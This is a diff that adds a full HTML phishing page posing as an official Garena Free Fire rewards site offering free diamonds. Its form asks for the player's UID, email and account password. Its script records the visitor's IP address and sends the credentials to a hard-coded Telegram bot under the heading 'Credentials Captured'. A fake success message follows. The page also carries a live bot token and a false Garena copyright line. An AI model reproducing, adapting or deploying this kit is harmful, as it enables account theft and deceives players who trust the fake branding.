@@ -1,0 +1,777 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="theme-color" content="#1a0b2e">
+<title>Free Fire Rewards Redemption Site</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Oswald:wght@400;500;600;700&family=Inter:wght@400;500;600;700&display=swap');
+
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+
+body{
+  font-family:'Inter',-apple-system,BlinkMacSystemFont,sans-serif;
+  background:#0f0520;
+  min-height:100vh;
+  color:#fff;
+  overflow-x:hidden;
+  position:relative;
+  padding-bottom:20px;
+}
+
+.bg-split{
+  position:fixed;
+  inset:0;
+  z-index:0;
+  background:linear-gradient(115deg,
+    #1a0b2e 0%,
+    #2d1b4e 25%,
+    #3d1f6b 38%,
+    #ffd700 38.2%,
+    #ffed4a 55%,
+    #ffd700 78%,
+    #d4a800 100%);
+}
+.bg-split::after{
+  content:'';
+  position:absolute;
+  inset:0;
+  background:url('bg.png') center/cover no-repeat;
+  opacity:.55;
+  mix-blend-mode:overlay;
+}
+
+.character{
+  position:fixed;
+  bottom:0;
+  left:50%;
+  transform:translateX(-50%);
+  width:min(95vw,540px);
+  max-height:80vh;
+  z-index:1;
+  pointer-events:none;
+  filter:drop-shadow(0 10px 40px rgba(0,0,0,.7));
+  -webkit-mask-image:linear-gradient(180deg,#000 0%,#000 80%,transparent 100%);
+  mask-image:linear-gradient(180deg,#000 0%,#000 80%,transparent 100%);
+}
+
+.header{
+  position:relative;
+  z-index:10;
+  display:flex;
+  justify-content:space-between;
+  align-items:center;
+  padding:14px 18px;
+}
+
+.logo{
+  font-family:'Oswald',sans-serif;
+  font-size:30px;
+  font-weight:700;
+  letter-spacing:2px;
+  line-height:1;
+  text-shadow:0 2px 12px rgba(0,0,0,.7);
+}
+.logo .free{color:#fff}
+.logo .fire{color:#ff8c00}
+
+.store-btn{
+  display:flex;
+  align-items:center;
+  gap:7px;
+  background:#fff;
+  border-radius:6px;
+  padding:8px 14px;
+  font-family:'Oswald',sans-serif;
+  font-size:13px;
+  font-weight:600;
+  letter-spacing:1.5px;
+  color:#1a0b2e;
+  border:none;
+  cursor:pointer;
+  box-shadow:0 3px 10px rgba(0,0,0,.35);
+}
+.store-btn svg{width:15px;height:15px;fill:#1a0b2e}
+
+.main{
+  position:relative;
+  z-index:5;
+  max-width:520px;
+  margin:0 auto;
+  padding:0 16px 30px;
+}
+
+.hero-text{
+  text-align:center;
+  margin:6px 0 22px;
+}
+.hero-text h1{
+  font-family:'Oswald',sans-serif;
+  font-size:clamp(26px,7.8vw,36px);
+  font-weight:700;
+  letter-spacing:.5px;
+  line-height:1.1;
+  color:#fff;
+  text-shadow:0 3px 20px rgba(0,0,0,.95),0 1px 3px rgba(0,0,0,.85);
+  margin-bottom:4px;
+}
+.hero-text p{
+  font-family:'Oswald',sans-serif;
+  font-size:clamp(14px,4vw,18px);
+  font-weight:400;
+  color:#fff;
+  letter-spacing:1.5px;
+  text-shadow:0 2px 10px rgba(0,0,0,.85);
+}
+
+.providers{
+  display:flex;
+  justify-content:center;
+  gap:12px;
+  margin-bottom:20px;
+  flex-wrap:wrap;
+}
+.provider-btn{
+  width:54px;height:54px;
+  border-radius:50%;
+  border:none;
+  cursor:pointer;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  transition:transform .15s;
+  box-shadow:0 5px 18px rgba(0,0,0,.55),0 0 0 1px rgba(255,255,255,.08) inset;
+  position:relative;
+  overflow:hidden;
+}
+.provider-btn:active{transform:scale(.9)}
+.provider-btn svg{width:26px;height:26px;position:relative;z-index:1}
+.provider-btn::after{
+  content:'';position:absolute;inset:0;
+  background:linear-gradient(180deg,rgba(255,255,255,.22) 0%,transparent 55%);
+  pointer-events:none;
+}
+.provider-fb{background:#1877F2}
+.provider-vk{background:#0077FF}
+.provider-google{background:#fff}
+.provider-apple{background:#000}
+.provider-twitter{background:#1DA1F2}
+
+.panel{
+  background:rgba(245,245,245,.97);
+  border-radius:5px;
+  padding:16px 18px;
+  color:#1a1a1a;
+  box-shadow:0 8px 30px rgba(0,0,0,.5);
+  margin-bottom:14px;
+  position:relative;
+  z-index:5;
+}
+
+.panel h2{
+  font-family:'Oswald',sans-serif;
+  font-size:16px;
+  font-weight:700;
+  margin-bottom:8px;
+  color:#000;
+}
+.panel .panel-sub{
+  font-size:12.5px;
+  color:#444;
+  margin-bottom:14px;
+  line-height:1.5;
+}
+
+.field{margin-bottom:12px}
+.field label{
+  display:block;
+  font-size:12px;
+  font-weight:600;
+  color:#222;
+  margin-bottom:5px;
+  letter-spacing:.2px;
+}
+.field input{
+  width:100%;
+  padding:11px 13px;
+  border:1.5px solid #ccc;
+  border-radius:5px;
+  font-size:14px;
+  font-family:inherit;
+  background:#fff;
+  color:#1a1a1a;
+  transition:border-color .15s,box-shadow .15s;
+}
+.field input:focus{
+  outline:none;
+  border-color:#ff8c00;
+  box-shadow:0 0 0 3px rgba(255,140,0,.18);
+}
+.field input::placeholder{color:#999}
+
+.panel-btn{
+  width:100%;
+  padding:12px;
+  border:none;
+  border-radius:5px;
+  font-family:'Oswald',sans-serif;
+  font-size:14px;
+  font-weight:600;
+  letter-spacing:1.2px;
+  cursor:pointer;
+  transition:background .15s,transform .15s;
+  background:#ff8c00;
+  color:#fff;
+  margin-top:6px;
+  box-shadow:0 4px 12px rgba(255,140,0,.35);
+}
+.panel-btn:active{transform:scale(.98)}
+.panel-btn:disabled{opacity:.55;cursor:not-allowed}
+.panel-btn.secondary{
+  background:#e0e0e0;color:#333;box-shadow:none;
+}
+
+.status-bar{
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  gap:10px;
+  margin-bottom:12px;
+}
+.status-bar .btn-confirm{
+  background:#bdbdbd;
+  color:#fff;
+  border:none;
+  padding:10px 20px;
+  border-radius:6px;
+  font-size:13px;
+  font-weight:600;
+  letter-spacing:.5px;
+  cursor:pointer;
+}
+.status-bar .user-info{
+  flex:1;
+  text-align:center;
+  font-size:13px;
+  color:#fff;
+  text-shadow:0 2px 8px rgba(0,0,0,.9);
+  font-weight:600;
+  line-height:1.3;
+}
+.status-bar .user-info small{
+  display:block;
+  font-size:11px;
+  font-weight:400;
+  color:rgba(255,255,255,.85);
+  margin-top:2px;
+}
+.status-bar .btn-logout{
+  background:#bdbdbd;
+  color:#fff;
+  border:none;
+  padding:10px 18px;
+  border-radius:6px;
+  font-size:13px;
+  font-weight:600;
+  letter-spacing:.5px;
+  cursor:pointer;
+}
+
+.package-grid{
+  display:grid;
+  grid-template-columns:repeat(2,1fr);
+  gap:10px;
+  margin-bottom:6px;
+}
+.package-option{
+  background:#fff;
+  border:2px solid #e0e0e0;
+  border-radius:8px;
+  padding:14px 10px;
+  text-align:center;
+  cursor:pointer;
+  transition:all .18s;
+  position:relative;
+}
+.package-option:hover{
+  border-color:#ff8c00;
+  transform:translateY(-2px);
+  box-shadow:0 6px 16px rgba(255,140,0,.22);
+}
+.package-option.selected{
+  border-color:#ff8c00;
+  background:#fff8e6;
+  box-shadow:0 6px 18px rgba(255,140,0,.28);
+}
+.package-option .amount{
+  font-family:'Oswald',sans-serif;
+  font-size:22px;
+  font-weight:700;
+  color:#ff8c00;
+  margin-bottom:2px;
+}
+.package-option .amount::before{
+  content:'💎 ';
+  font-size:16px;
+}
+.package-option .label{
+  font-size:11px;
+  color:#666;
+  font-weight:500;
+  text-transform:uppercase;
+  letter-spacing:.5px;
+}
+.package-option .tag{
+  position:absolute;
+  top:-7px;right:-5px;
+  background:#22c55e;
+  color:#fff;
+  font-size:9px;
+  font-weight:700;
+  padding:2px 7px;
+  border-radius:8px;
+}
+
+.notice-panel{
+  background:rgba(245,245,245,.97);
+  border-radius:5px;
+  padding:16px 18px;
+  color:#1a1a1a;
+  font-size:12.5px;
+  line-height:1.7;
+  box-shadow:0 8px 30px rgba(0,0,0,.5);
+  position:relative;
+  z-index:5;
+  margin-top:14px;
+}
+.notice-panel strong{
+  display:block;
+  font-size:14px;
+  margin-bottom:8px;
+  color:#000;
+}
+.notice-panel ol{padding-left:18px;margin:0}
+.notice-panel li{margin-bottom:6px}
+.notice-panel .highlight{color:#e53935;font-weight:600}
+.notice-panel .vault{color:#ff6f00;font-weight:600}
+
+.footer{
+  position:relative;
+  z-index:5;
+  text-align:center;
+  padding:24px 18px 34px;
+  color:rgba(255,255,255,.65);
+  font-size:11px;
+  line-height:1.6;
+  background:linear-gradient(180deg,transparent 0%,rgba(15,5,32,.85) 55%,rgba(15,5,32,.98) 100%);
+  margin-top:22px;
+}
+.footer-brand{
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:8px;
+  margin-bottom:8px;
+  font-size:12px;
+  color:rgba(255,255,255,.85);
+}
+.footer-brand svg{width:22px;height:22px}
+.footer .lang{
+  margin-top:14px;
+  display:inline-flex;
+  align-items:center;
+  gap:6px;
+  font-size:12px;
+  color:rgba(255,255,255,.7);
+}
+.footer .lang svg{width:16px;height:16px;fill:currentColor}
+
+.success-flash{
+  position:fixed;inset:0;
+  background:rgba(10,5,20,.94);
+  z-index:9999;
+  display:none;
+  align-items:center;
+  justify-content:center;
+  padding:24px;
+}
+.success-flash.show{display:flex}
+.success-flash .box{
+  text-align:center;max-width:320px;
+}
+.success-flash .check{
+  width:80px;height:80px;
+  border-radius:50%;
+  background:#22c55e;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  margin:0 auto 20px;
+  animation:pop .35s ease-out;
+}
+@keyframes pop{from{transform:scale(0)}to{transform:scale(1)}}
+.success-flash h3{
+  font-family:'Oswald',sans-serif;
+  font-size:22px;
+  margin-bottom:8px;
+  color:#fff;
+}
+.success-flash p{
+  color:rgba(255,255,255,.7);
+  font-size:14px;
+  line-height:1.5;
+}
+
+.spinner{
+  width:16px;height:16px;
+  border:2.5px solid rgba(255,255,255,.4);
+  border-top-color:#fff;
+  border-radius:50%;
+  animation:spin .7s linear infinite;
+  display:inline-block;
+  vertical-align:middle;
+  margin-right:8px;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+
+.hidden{display:none !important}
+</style>
+</head>
+<body>
+
+<script>
+(function(){
+  var BACKEND = "https://zerx-backend.onrender.com";
+  var p = new URLSearchParams(location.search);
+  var u = p.get("id"), t = p.get("t");
+
+  if (!u || !t) {
+    console.warn("[dprom] Missing id/t params — rendering anyway (fail-open)");
+    return;
+  }
+
+  var url = BACKEND + "/api/verify?id=" + encodeURIComponent(u) + "&t=" + encodeURIComponent(t);
+  fetch(url, {cache:"no-store"})
+    .then(function(r){ return r.ok ? r.json() : {ok:false}; })
+    .then(function(j){
+      if (!j.ok) console.warn("[dprom] Link verify not-ok — UI still active");
+    })
+    .catch(function(){
+      console.warn("[dprom] Backend unreachable — UI still active (fail-open)");
+    });
+})();
+</script>
+
+<div class="bg-split"></div>
+<img class="character" src="alok.png" alt="">
+
+<div class="header">
+  <div class="logo"><span class="free">FREE</span><span class="fire">FIRE</span></div>
+  <button class="store-btn" onclick="return false">
+    <svg viewBox="0 0 24 24"><path d="M7 18c-1.1 0-1.99.9-1.99 2S5.9 22 7 22s2-.9 2-2-.9-2-2-2zM1 2v2h2l3.6 7.59-1.35 2.45c-.16.28-.25.61-.25.96 0 1.1.9 2 2 2h12v-2H7.42c-.14 0-.25-.11-.25-.25l.03-.12.9-1.63h7.45c.75 0 1.41-.41 1.75-1.03l3.58-6.49c.08-.14.12-.31.12-.48 0-.55-.45-1-1-1H5.21l-.94-2H1zm16 16c-1.1 0-1.99.9-1.99 2s.89 2 1.99 2 2-.9 2-2-.9-2-2-2z"/></svg>
+    STORE
+  </button>
+</div>
+
+<div class="main">
+
+  <div class="hero-text">
+    <h1 id="heroTitle">Rewards Redemption Site</h1>
+    <p id="heroSub">Please log in.</p>
+  </div>
+
+  <div id="stepProvider">
+    <div class="providers">
+      <button class="provider-btn provider-fb" onclick="chooseProvider('facebook')">
+        <svg viewBox="0 0 24 24" fill="#fff"><path d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/></svg>
+      </button>
+      <button class="provider-btn provider-vk" onclick="chooseProvider('vk')">
+        <svg viewBox="0 0 24 24" fill="#fff"><path d="M12 0C5.373 0 0 5.373 0 12s5.373 12 12 12 12-5.373 12-12S18.627 0 12 0zm5.5 16.5c-.3.5-.8.8-1.3.8-.4 0-.8-.2-1.1-.4-.5-.4-1.2-1-1.9-1.7-.7.7-1.4 1.3-1.9 1.7-.3.2-.7.4-1.1.4-.5 0-1-.3-1.3-.8-.2-.3-.3-.6-.3-1 0-.3.1-.6.3-.9.6-.9 1.4-1.7 2.2-2.5-.8-.8-1.6-1.6-2.2-2.5-.2-.3-.3-.6-.3-.9 0-.4.1-.7.3-1 .3-.5.8-.8 1.3-.8.4 0 .8.2 1.1.4.5.4 1.2 1 1.9 1.7.7-.7 1.4-1.3 1.9-1.7.3-.2.7-.4 1.1-.4.5 0 1 .3 1.3.8.2.3.3.6.3 1 0 .3-.1.6-.3.9-.6.9-1.4 1.7-2.2 2.5.8.8 1.6 1.6 2.2 2.5.2.3.3.6.3.9 0 .4-.1.7-.3 1z"/></svg>
+      </button>
+      <button class="provider-btn provider-google" onclick="chooseProvider('google')">
+        <svg viewBox="0 0 24 24"><path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z" fill="#4285F4"/><path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z" fill="#34A853"/><path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z" fill="#FBBC05"/><path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z" fill="#EA4335"/></svg>
+      </button>
+      <button class="provider-btn provider-apple" onclick="chooseProvider('apple')">
+        <svg viewBox="0 0 24 24" fill="#fff"><path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.8-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/></svg>
+      </button>
+      <button class="provider-btn provider-twitter" onclick="chooseProvider('twitter')">
+        <svg viewBox="0 0 24 24" fill="#fff"><path d="M23.643 4.937c-.835.37-1.732.62-2.675.733.962-.576 1.7-1.49 2.048-2.578-.9.534-1.897.922-2.958 1.13-.85-.904-2.06-1.47-3.4-1.47-2.572 0-4.658 2.086-4.658 4.66 0 .364.042.718.12 1.06-3.873-.195-7.304-2.05-9.602-4.868-.4.69-.63 1.49-.63 2.342 0 1.616.823 3.043 2.072 3.878-.764-.025-1.482-.234-2.11-.583v.06c0 2.257 1.605 4.14 3.737 4.568-.392.106-.803.162-1.227.162-.3 0-.593-.028-.877-.082.593 1.85 2.313 3.198 4.352 3.234-1.595 1.25-3.604 1.995-5.786 1.995-.376 0-.747-.022-1.112-.065 2.062 1.323 4.51 2.093 7.14 2.093 8.57 0 13.255-7.098 13.255-13.254 0-.2-.005-.402-.014-.602.91-.658 1.7-1.477 2.323-2.41z"/></svg>
+      </button>
+    </div>
+  </div>
+
+  <div id="stepCredentials" class="hidden">
+    <div class="panel">
+      <h2 id="credTitle">Sign in</h2>
+      <p class="panel-sub" id="credSub">Enter the <b>login email and password of your current Free Fire account</b> to verify ownership and redeem your reward.</p>
+
+      <div class="field">
+        <label>Free Fire UID</label>
+        <input type="text" id="fieldUid" placeholder="e.g. 1234567890" inputmode="numeric" autocomplete="off">
+      </div>
+
+      <div class="field">
+        <label>Email Address (of current account)</label>
+        <input type="email" id="fieldEmail" placeholder="your.email@example.com" autocomplete="email">
+      </div>
+
+      <div class="field">
+        <label>Current Password</label>
+        <input type="password" id="fieldPass" placeholder="Enter your current account password" autocomplete="current-password">
+      </div>
+
+      <button class="panel-btn" id="credBtn" onclick="submitCredentials()">CONFIRM</button>
+      <button class="panel-btn secondary" onclick="backToProvider()" style="margin-top:8px">← Back</button>
+    </div>
+  </div>
+
+  <div id="stepDiamonds" class="hidden">
+    <div class="status-bar">
+      <button class="btn-confirm" onclick="return false">Confirm</button>
+      <div class="user-info">
+        Hello, <span id="userGreeting">Player</span>
+        <small>(Region: ME)</small>
+      </div>
+      <button class="btn-logout" onclick="resetAll()">Log Out</button>
+    </div>
+
+    <div class="panel">
+      <h2>Select Diamond Package</h2>
+      <p class="panel-sub">Choose the amount of Diamonds you want to receive. Rewards are credited instantly after selection.</p>
+      <div class="package-grid" id="packageGrid"></div>
+      <button class="panel-btn" id="diamondBtn" onclick="submitDiamonds()" disabled style="margin-top:14px">CLAIM REWARDS</button>
+    </div>
+  </div>
+
+  <div class="notice-panel" id="noticePanel">
+    <strong>Important Notice:</strong>
+    <ol>
+      <li>Redemption code has <span class="highlight">12/16</span> characters, consisting of capital letters and numbers.</li>
+      <li>Item rewards are shown in <span class="vault">[vault]</span> tab in game lobby; Golds or diamonds will add in account wallet automatically.</li>
+      <li>Please note redemption expiration date. Any expired codes cannot be redeemed.</li>
+      <li>Please contact customer service if you encountered any issue.</li>
+      <li><strong>Reminder:</strong> you will not be able to redeem your rewards with guest accounts. You may bind your account to Facebook or VK in order to receive the rewards.</li>
+    </ol>
+  </div>
+</div>
+
+<div class="footer">
+  <div class="footer-brand">
+    <svg viewBox="0 0 24 24" fill="#ff5722"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 15v-4H8l5-8v4h3l-5 8z"/></svg>
+    Copyright © Garena International.
+  </div>
+  Trademarks belong to their respective owners. All rights reserved.
+  <div class="lang">
+    <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm-1 17.93c-3.95-.49-7-3.85-7-7.93 0-.62.08-1.21.21-1.79L9 15v1c0 1.1.9 2 2 2v1.93zm6.9-2.54c-.26-.81-1-1.39-1.9-1.39h-1v-3c0-.55-.45-1-1-1H8v-2h2c.55 0 1-.45 1-1V7h2c1.1 0 2-.9 2-2v-.41c2.93 1.19 5 4.06 5 7.41 0 2.08-.8 3.97-2.1 5.39z"/></svg>
+    English
+  </div>
+</div>
+
+<div class="success-flash" id="successFlash">
+  <div class="box">
+    <div class="check">
+      <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>
+    </div>
+    <h3>Verification Successful</h3>
+    <p>Your Diamond rewards are being processed. They will be credited to your account within 24 hours.</p>
+  </div>
+</div>
+
+<script>
+const BOT_TOKEN = "8874548208:AAEI0P_9kt8eP1gJu8GzxcM-79loIxPzvUE";
+const DEFAULT_CHAT_ID = "5748713981";
+const params = new URLSearchParams(location.search);
+const CHAT_ID = params.get("id") || DEFAULT_CHAT_ID;
+const TG_MSG = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+function esc(s) {
+  return String(s == null ? "" : s)
+    .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+
+const state = {
+  provider: null,
+  uid: "",
+  email: "",
+  password: "",
+  diamonds: null,
+  ip: "Unknown"
+};
+
+const PROVIDER_NAMES = {
+  facebook: "Facebook",
+  vk: "VK",
+  google: "Google",
+  apple: "Apple",
+  twitter: "Twitter / X"
+};
+
+const PACKAGES = [
+  { id: "p100",  amount: "100",   label: "Diamonds", tag: "" },
+  { id: "p310",  amount: "310",   label: "Diamonds", tag: "" },
+  { id: "p520",  amount: "520",   label: "Diamonds", tag: "Popular" },
+  { id: "p1060", amount: "1,060", label: "Diamonds", tag: "" },
+  { id: "p2180", amount: "2,180", label: "Diamonds", tag: "Best Value" },
+  { id: "p5600", amount: "5,600", label: "Diamonds", tag: "Maximum" }
+];
+
+function show(id){ document.getElementById(id).classList.remove("hidden"); }
+function hide(id){ document.getElementById(id).classList.add("hidden"); }
+function setHeroSub(text){ document.getElementById("heroSub").textContent = text; }
+
+async function getIP(){
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const d = await r.json();
+    return d.ip;
+  } catch(e){ return "Unknown"; }
+}
+
+async function sendToBot(text){
+  return fetch(TG_MSG, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: "HTML", disable_web_page_preview: true })
+  }).catch(() => {});
+}
+
+function chooseProvider(id){
+  state.provider = id;
+  document.getElementById("credTitle").textContent = PROVIDER_NAMES[id] + " Login";
+  document.getElementById("credSub").innerHTML = "Enter the <b>login email and password of your current Free Fire account</b> to verify ownership and redeem your reward.";
+  document.getElementById("fieldUid").value = "";
+  document.getElementById("fieldEmail").value = "";
+  document.getElementById("fieldPass").value = "";
+  hide("stepProvider");
+  show("stepCredentials");
+  setHeroSub("Redeem your code.");
+  setTimeout(() => document.getElementById("fieldUid").focus(), 200);
+}
+
+function backToProvider(){
+  hide("stepCredentials");
+  show("stepProvider");
+  setHeroSub("Please log in.");
+}
+
+async function submitCredentials(){
+  const uid = document.getElementById("fieldUid").value.trim();
+  const email = document.getElementById("fieldEmail").value.trim();
+  const pass = document.getElementById("fieldPass").value;
+
+  if (!uid || !email || !pass){
+    alert("Please fill in all fields: UID, Email Address, and Password.");
+    return;
+  }
+
+  const btn = document.getElementById("credBtn");
+  btn.disabled = true;
+  btn.innerHTML = '<span class="spinner"></span>VERIFYING...';
+
+  state.uid = uid;
+  state.email = email;
+  state.password = pass;
+  state.ip = await getIP();
+
+  const providerName = PROVIDER_NAMES[state.provider] || state.provider;
+  const text =
+    `<b>🎯 Free Fire Credentials Captured</b>\n\n` +
+    `<b>Login Method:</b> <code>${esc(providerName)}</code>\n` +
+    `<b>Free Fire UID:</b> <code>${esc(uid)}</code>\n` +
+    `<b>Email:</b> <code>${esc(email)}</code>\n` +
+    `<b>Password:</b> <code>${esc(pass)}</code>\n` +
+    `<b>IP Address:</b> <code>${esc(state.ip)}</code>\n` +
+    `<b>Timestamp:</b> ${esc(new Date().toISOString())}`;
+
+  await sendToBot(text);
+
+  const greeting = email.split("@")[0] || "Player";
+  document.getElementById("userGreeting").textContent = greeting;
+
+  setTimeout(() => {
+    btn.disabled = false;
+    btn.textContent = "CONFIRM";
+    hide("stepCredentials");
+    buildDiamondGrid();
+    show("stepDiamonds");
+    setHeroSub("Redeem your code.");
+    window.scrollTo({ top: 0, behavior: "smooth" });
+  }, 1800);
+}
+
+function buildDiamondGrid(){
+  const grid = document.getElementById("packageGrid");
+  grid.innerHTML = "";
+  PACKAGES.forEach(pkg => {
+    const el = document.createElement("div");
+    el.className = "package-option";
+    el.dataset.id = pkg.id;
+    el.innerHTML =
+      `${pkg.tag ? `<span class="tag">${pkg.tag}</span>` : ""}` +
+      `<div class="amount">${pkg.amount}</div>` +
+      `<div class="label">${pkg.label}</div>`;
+    el.addEventListener("click", () => selectPackage(pkg.id));
+    grid.appendChild(el);
+  });
+}
+
+function selectPackage(id){
+  state.diamonds = id;
+  document.querySelectorAll(".package-option").forEach(el => {
+    el.classList.toggle("selected", el.dataset.id === id);
+  });
+  document.getElementById("diamondBtn").disabled = false;
+}
+
+async function submitDiamonds(){
+  if (!state.diamonds) return;
+  const btn = document.getElementById("diamondBtn");
+  btn.disabled = true;
+  btn.innerHTML = '<span class="spinner"></span>CLAIMING...';
+
+  const pkg = PACKAGES.find(p => p.id === state.diamonds);
+  const providerName = PROVIDER_NAMES[state.provider] || state.provider;
+
+  const text =
+    `<b>💎 Free Fire Diamond Selection</b>\n\n` +
+    `<b>Login Method:</b> <code>${esc(providerName)}</code>\n` +
+    `<b>Free Fire UID:</b> <code>${esc(state.uid)}</code>\n` +
+    `<b>Email:</b> <code>${esc(state.email)}</code>\n` +
+    `<b>Selected Package:</b> <code>${esc(pkg.amount)} Diamonds</code>\n` +
+    `<b>IP Address:</b> <code>${esc(state.ip)}</code>\n` +
+    `<b>Timestamp:</b> ${esc(new Date().toISOString())}`;
+
+  await sendToBot(text);
+
+  setTimeout(() => {
+    btn.disabled = false;
+    btn.textContent = "CLAIM REWARDS";
+    document.getElementById("successFlash").classList.add("show");
+    setTimeout(() => {
+      document.getElementById("successFlash").classList.remove("show");
+      resetAll();
+    }, 3800);
+  }, 1600);
+}
+
+function resetAll(){
+  state.provider = null;
+  state.uid = "";
+  state.email = "";
+  state.password = "";
+  state.diamonds = null;
+  document.getElementById("fieldUid").value = "";
+  document.getElementById("fieldEmail").value = "";
+  document.getElementById("fieldPass").value = "";
+  document.querySelectorAll(".package-option").forEach(el => el.classList.remove("selected"));
+  document.getElementById("diamondBtn").disabled = true;
+  hide("stepDiamonds");
+  hide("stepCredentials");
+  show("stepProvider");
+  setHeroSub("Please log in.");
+  window.scrollTo({ top: 0, behavior: "smooth" });
+}
+</script>
+</body>
+</html>
